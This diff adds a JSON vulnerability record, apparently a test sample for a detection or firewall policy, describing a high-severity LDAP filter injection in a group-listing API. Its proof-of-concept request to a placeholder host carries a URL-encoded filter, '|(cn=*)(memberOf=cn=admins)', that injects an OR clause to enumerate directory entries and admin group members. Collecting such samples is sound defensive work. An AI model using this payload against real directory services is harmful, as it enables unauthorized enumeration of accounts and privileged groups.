@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0070",
+  "vuln_type": "ldap_injection",
+  "cwe": "CWE-90",
+  "title": "组查询接口 LDAP 编码过滤器注入",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "dir.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://dir.example.com/api/group/list?filter=%7C%28cn%3D*%29%28memberOf%3Dcn%3Dadmins%29",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://dir.example.com/"
+    },
+    "query": {"filter": "|(cn=*)(memberOf=cn=admins)"},
+    "client_ip": "203.0.113.126"
+  },
+  "description": "变体样本：URL 编码的 LDAP 过滤器注入，走 default 兜底策略组合"
+}
